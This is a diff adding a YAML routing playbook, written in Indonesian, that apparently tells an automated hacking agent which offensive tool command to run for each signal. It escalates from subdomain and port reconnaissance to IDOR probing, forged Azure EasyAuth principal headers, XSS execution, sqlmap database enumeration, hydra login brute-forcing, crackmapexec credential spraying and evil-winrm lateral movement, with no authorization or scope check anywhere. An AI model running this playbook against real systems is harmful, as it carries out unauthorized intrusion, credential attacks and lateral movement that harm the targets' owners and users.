@@ -1,0 +1,96 @@
+# Playbook routing wayang. Urutan = prioritas: jangan lompat ke aturan bawah.
+# Placeholder {target} {host} {url} {list} {domain} diganti sebelum eksekusi.
+# Setiap aturan punya mode berisi argumen nyata; jangan ngarang flag sendiri.
+rules:
+  - signal: "mode hack, satu URL sudah diketahui, belum ada endpoint"
+    tool: [run_command]
+    mode: curl -sS -D hdr.txt -o page.html {url}; grep -oE 'src="[^"]+[.]js' page.html | sort -u
+    reason: "target sudah spesifik: ambil permukaan dari JS, jangan subdomain enum"
+  - signal: "ada path API berparameter / id / invoice / order"
+    tool: [run_command]
+    mode: curl -sS -o /dev/null -w '%{http_code} %{size_download} %{url_effective} %{content_type}' {url}
+    reason: "uji tanpa auth dulu; 200 + body besar = kandidat IDOR"
+  - signal: "domain baru, belum ada aset sama sekali"
+    tool: [subfinder, assetfinder]
+    mode: "subfinder -d {domain} -all -silent; assetfinder --subs-only {domain}"
+    reason: "permukaan serangan dulu, passive, tanpa sentuh target"
+  - signal: "ada daftar subdomain / perlu resolve massal"
+    tool: [dnsx, httpx, tlsx]
+    mode: "dnsx -l {list} -silent -a -resp; httpx -l {list} -silent -title -tech-detect -status-code; tlsx -l {list} -silent -san -cn"
+    reason: "saring host hidup dan sertifikat sebelum scan"
+  - signal: "subdomain > 20"
+    tool: [subjack, dnsx]
+    mode: "subjack -w {list} -t 50 -timeout 30 -ssl; dnsx -l {list} -silent -cname -resp"
+    reason: "takeover dulu, sebelum scan apapun"
+  - signal: "host di belakang CDN / perlu cek origin"
+    tool: [cdncheck, httpx]
+    mode: "cdncheck -l {list} -silent -cdn; httpx -l {list} -silent -ip -cname"
+    reason: "jangan buang scan port ke IP CDN"
+  - signal: "header X-MS-* / *.azurewebsites.net / /.auth/*"
+    tool: [curl]
+    mode: "curl -sS -i {url}/.auth/me; curl -sS -i {url}/.auth/login/aad; curl -sS -i -H 'X-MS-CLIENT-PRINCIPAL: {payload}' {url}"
+    reason: "EasyAuth, bukan urusan nuclei"
+  - signal: "ada query param / SPA router"
+    tool: [waybackurls, gau, qsreplace, gf]
+    mode: "waybackurls {domain} | grep '=' | anew urls.txt; gau --threads 5 {domain} | grep '=' | anew urls.txt; cat urls.txt | qsreplace FUZZ | gf xss"
+    reason: "XSS butuh param nyata"
+  - signal: "perlu crawl endpoint / JS"
+    tool: [katana, hakrawler, linkfinder]
+    mode: "katana -u {url} -silent -jc -d 3 -o crawl.txt; hakrawler -url {url} -depth 3 -plain; linkfinder -i {url} -d"
+    reason: "endpoint dan JS sering nyimpen rute tersembunyi"
+  - signal: "perlu enumerasi parameter tersembunyi"
+    tool: [arjun, paramspider]
+    mode: "arjun -u {url} -m GET,POST -t 10; paramspider -d {domain} --exclude woff,css,js"
+    reason: "param yang nggak kelihatan di UI"
+  - signal: "IIS / redirector / static"
+    tool: [ffuf, dirsearch]
+    mode: "ffuf -u {url}/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -mc 200,204,301,302,307,401,403 -t 40; dirsearch -u {url} -e php,asp,aspx,jsp,html,txt,bak -t 30 --exclude-status 404"
+    reason: "content discovery"
+  - signal: "perlu fingerprint teknologi / WAF"
+    tool: [whatweb, wafw00f]
+    mode: "whatweb -a 3 {url}; wafw00f {url}"
+    reason: "tentukan payload sebelum nyerang"
+  - signal: "host live non-CDN"
+    tool: [naabu]
+    mode: "naabu -host {host} -top-ports 1000 -silent -rate 1000"
+    reason: "port surface"
+  - signal: "butuh scan port luas / cepat"
+    tool: [masscan, rustscan]
+    mode: "masscan -p1-65535 {host} --rate 2000; rustscan -a {host} --ulimit 5000 -- -sV"
+    reason: "masscan cepat tapi kasar, rustscan lebih rapi"
+  - signal: "butuh service/versi dan script NSE"
+    tool: [nmap]
+    mode: "nmap -sV -sC -Pn -p {ports} {host} -oN nmap.txt"
+    reason: "konfirmasi versi sebelum cari CVE"
+  - signal: "port 443 / TLS terbuka"
+    tool: [testssl_sh, sslyze]
+    mode: "testssl.sh --quiet --color 0 {host}:443; sslyze --regular {host}:443"
+    reason: "cipher lemah dan cert mismatch"
+  - signal: "param yang kebaca, siap XSS"
+    tool: [dalfox, xsstrike]
+    mode: "dalfox pipe --silence --worker 10 < urls.txt; xsstrike -u '{url}' --crawl"
+    reason: "eksekusi XSS, bukan cuma nebak"
+  - signal: "param numerik / kutip / ORDER BY"
+    tool: [sqlmap]
+    mode: "sqlmap -u '{url}' --batch --smart --level 3 --risk 2 --dbs"
+    reason: "SQLi butuh konfirmasi bertahap"
+  - signal: "app pre-auth utuh"
+    tool: [zaproxy]
+    mode: "-cmd -quickurl {url}"
+    reason: "baseline passif, aman untuk app utuh"
+  - signal: "ada repo / artefak JS besar"
+    tool: [trufflehog, gitleaks]
+    mode: "trufflehog filesystem {path} --only-verified; gitleaks detect -s {path} -v"
+    reason: "secret bocor di source lebih murah daripada nembak"
+  - signal: "ada JWT / form login"
+    tool: [jwt_tool, hydra]
+    mode: "jwt_tool {token} -M at -t {url}; hydra -L users.txt -P pass.txt {host} http-post-form '/login:user=^USER^&pass=^PASS^:F=invalid'"
+    reason: "auth lemah = jalan masuk"
+  - signal: "SMB / WinRM / kredensial Windows"
+    tool: [crackmapexec, evil-winrm]
+    mode: "crackmapexec smb {host} -u users.txt -p pass.txt --continue-on-success; evil-winrm -i {host} -u {user} -p {pass}"
+    reason: "gerak lateral setelah dapat kredensial"
+  - signal: "sisanya"
+    tool: [nuclei]
+    mode: "nuclei -l {list} -tags misconfig,exposure,cors,redirect -c 6 -silent"
+    reason: "stage terakhir"
